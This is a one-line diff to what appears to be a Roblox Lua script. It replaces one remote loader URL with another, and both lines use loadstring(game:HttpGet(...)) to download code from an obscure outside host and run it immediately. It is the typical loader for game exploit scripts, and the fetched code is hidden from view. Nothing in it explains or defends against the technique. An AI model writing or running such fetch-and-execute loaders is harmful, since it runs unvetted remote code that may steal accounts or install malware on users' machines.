@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=7044834480480"))("7044834480480")
+loadstring(game:HttpGet("https://orrxl4-protector.com/api/raw?id=e0jjltfq"))()
